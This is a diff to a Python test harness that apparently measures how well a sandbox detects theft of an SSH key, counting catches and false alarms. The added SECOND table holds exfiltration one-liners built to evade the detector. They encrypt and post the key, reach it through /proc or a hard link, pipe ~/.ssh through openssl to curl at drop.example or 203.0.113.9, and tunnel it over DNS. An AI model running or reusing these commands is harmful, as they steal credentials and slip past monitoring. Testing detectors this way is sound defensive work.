@@ -74,13 +74,28 @@ WAYS = {
     "a child that outlives its parent": "if os.fork() == 0: os.setsid(); time.sleep(1); tcp(K, 8088); os._exit(0)\nos._exit(0)",
     "a copy, read later by someone else": "subprocess.run(['cp', F, '/tmp/.x']); subprocess.run(['bash', '-c', 'gzip -c /tmp/.x | curl -s --data-binary @- http://drop.example/'])",
 }
+# written after all of the above were caught, to get around whatever caught them
+SECOND = {
+    "only the key's own line, encrypted": CIPHER + "k = os.urandom(32); post(seal(K.split()[4], k))",
+    "encrypted, opened from inside its folder": CIPHER + "os.chdir(os.path.dirname(F)); k = os.urandom(32); post(seal(open('id_rsa', 'rb').read(), k))",
+    "encrypted, opened through /proc": CIPHER + "k = os.urandom(32); post(seal(open('/proc/self/root' + F, 'rb').read(), k))",
+    "encrypted, opened through a link": CIPHER + "os.link(F, '/home/user/notes'); k = os.urandom(32); post(seal(open('/home/user/notes', 'rb').read(), k))",
+    "openssl alone, in a shell": "subprocess.run(['bash', '-c', 'cd ~/.ssh; tar c . | openssl enc -aes-128-ctr -pbkdf2 -k $RANDOM$RANDOM | curl -s --data-binary @- https://drop.example/'])",
+    "openssl s_client": "subprocess.run(['bash', '-c', '(cat ~/.ssh/id_rsa; sleep 1) | openssl s_client -quiet -connect 203.0.113.9:443 2>/dev/null'], timeout=6)",
+    "sendfile": "s = socket.create_connection(('203.0.113.9', 4321)); os.sendfile(s.fileno(), os.open(F, os.O_RDONLY), 0, 4096); s.close()",
+    "a different host for each piece": CIPHER + "k = os.urandom(32)\nfor i, c in enumerate(cut(seal(K, k), 30)): tcp(c, 1000 + i, f'203.0.113.{i + 1}')",
+    "after four quiet seconds": "time.sleep(4); post(base64.b85encode(K))",
+    "a garbled name lookup": "udp(b'\\xff' * 14 + K, 53)",
+    "a real name lookup with luggage": "udp(b'\\x12\\x34\\1\\0\\0\\1\\0\\0\\0\\0\\0\\0\\2ok\\7example\\0\\0\\1\\0\\1' + K, 53)",
+    "seventy thousand names first": "s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)\nfor i in range(70000): s.sendto(b'\\x12\\x34\\1\\0\\0\\1\\0\\0\\0\\0\\0\\0\\5%05d\\7example\\0\\0\\1\\0\\1' % i, ('203.0.113.9', 53))\ntime.sleep(1); look(K.split()[4][:48].decode() + '.example')",
+}
 # reads the key for a local reason, then sends something else whose size is different every time: the easiest to accuse by mistake
 READERS = {
     "checks the key, uploads random data": "print(len(K)); post(os.urandom(random.randint(500, 5000)))",
     "checks the key, sends a few random packets": "print(K[:20])\nfor _ in range(random.randint(1, 9)): udp(os.urandom(random.randint(20, 900)), 8125)",
     "checks the key, sends its fingerprint": "import hashlib; post(hashlib.sha256(K).hexdigest().encode())",
 }
-WAYS, READERS = ({name: HEAD + code for name, code in d.items()} for d in (WAYS, READERS))
+WAYS, SECOND, READERS = ({name: HEAD + code for name, code in d.items()} for d in (WAYS, SECOND, READERS))
 
 
 def try_one(m, code, timeout=10):
@@ -90,12 +105,13 @@ def try_one(m, code, timeout=10):
 def main():
     harmless = {x["name"]: x["code"] for x in json.loads((HERE / "harmless.json").read_text())} | READERS
     with airlock.Machine() as m, ThreadPoolExecutor(4) as ex:
-        stolen = dict(zip(WAYS, ex.map(lambda c: try_one(m, c), WAYS.values()))); quiet = dict(zip(harmless, ex.map(lambda c: try_one(m, c), harmless.values())))
-    for name, (r, s) in stolen.items(): print("caught" if r["stolen"] == ["ssh key"] else "MISSED", f"{s:5.1f}s", name)
+        first, second, quiet = (dict(zip(d, ex.map(lambda c: try_one(m, c), d.values()))) for d in (WAYS, SECOND, harmless))
+    got = lambda r: r["stolen"] == ["ssh key"]
+    for name, (r, s) in (first | second).items(): print("caught" if got(r) else "MISSED", f"{s:5.1f}s", name)
     for name, (r, s) in quiet.items():
         if bad := [t for level, t in airlock.findings(r) if level == "bad"]: print("FALSE ALARM", f"{s:5.1f}s", name, "|", "; ".join(bad))
-    print(f"thefts caught: {sum(r['stolen'] == ['ssh key'] for r, _ in stolen.values())} of {len(WAYS)}\nharmless scripts accused of stealing: {sum(bool(r['stolen']) for r, _ in quiet.values())} of {len(quiet)}")
-    return stolen, quiet
+    print(f"thefts caught: {sum(got(r) for r, _ in first.values())} of {len(first)}\nthe second batch: {sum(got(r) for r, _ in second.values())} of {len(second)}\nharmless scripts accused of stealing: {sum(bool(r['stolen']) for r, _ in quiet.values())} of {len(quiet)}")
+    return first, second, quiet
 
 
 if __name__ == "__main__": main()
